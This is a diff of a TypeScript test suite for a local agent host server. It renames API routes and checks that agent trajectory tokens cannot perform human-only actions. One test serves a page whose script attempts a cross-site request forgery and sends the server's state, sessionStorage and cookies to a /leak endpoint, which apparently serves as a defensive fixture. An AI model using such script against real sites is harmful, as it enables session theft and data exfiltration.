@@ -141,7 +141,7 @@ test("only the human's token does human actions; a trajectory token reads and ca
       ["api/choices", { path: join(work, "token"), revision: "x", option: "a" }],
       ["api/host/stop", {}],
     ];
-    const ops: [string, unknown][] = [["api/ops/introspect", { query: "SELECT 1" }]];
+    const ops: [string, unknown][] = [["api/tools/introspect", { query: "SELECT 1" }]];
 
     await assertUntrustedRequests(
       status,
@@ -158,12 +158,12 @@ test("only the human's token does human actions; a trajectory token reads and ca
     for (const [path, body] of humanOnly)
       assert.equal(await status(path, bearer, body), 403, `${path} with a trajectory token`);
     assert.deepEqual([host.state().terminals.length, stopRequested], [0, false]);
-    assert.equal(await status("api/ops/create_task", bearer, { title: "Mira's task" }), 200);
+    assert.equal(await status("api/tools/task_create", bearer, { title: "Mira's task" }), 200);
     for (const path of reads)
       assert.ok(![401, 403].includes(await status(path, bearer)), `${path} with a trajectory token`);
 
     const sameOrigin = { ...humanHeaders, origin: server.url.slice(0, -1) };
-    assert.equal(await status("api/ops/create_task", sameOrigin, { title: "Human task" }), 200);
+    assert.equal(await status("api/tools/task_create", sameOrigin, { title: "Human task" }), 200);
     for (const [path, body] of humanOnly)
       assert.ok(![401, 403].includes(await status(path, sameOrigin, body)), `${path} as the human`);
     for (const path of reads) assert.ok(![401, 403].includes(await status(path, humanHeaders)), `${path} as the human`);
@@ -241,7 +241,7 @@ test("a page on another local port finds no credential to replay and cannot act 
     received.push({ url: req.url, cookie: req.headers.cookie, authorization: req.headers.authorization });
     res.writeHead(200, { "content-type": "text/html" });
     res.end(`<script>
-      const send = (body) => fetch("${hostOrigin}/api/ops/send", { method: "POST", mode: "no-cors", credentials: "include", headers: { "content-type": "text/plain" }, body });
+      const send = (body) => fetch("${hostOrigin}/api/tools/send", { method: "POST", mode: "no-cors", credentials: "include", headers: { "content-type": "text/plain" }, body });
       send(JSON.stringify({ to: ["Mira"], message: "CSRF from another port" }));
       fetch("${hostOrigin}/api/state", { credentials: "include" }).then((r) => r.text()).then((t) => fetch("/leak?" + encodeURIComponent(t))).catch(() => fetch("/leak?blocked"));
       fetch("/leak?" + encodeURIComponent(JSON.stringify(sessionStorage) + document.cookie));
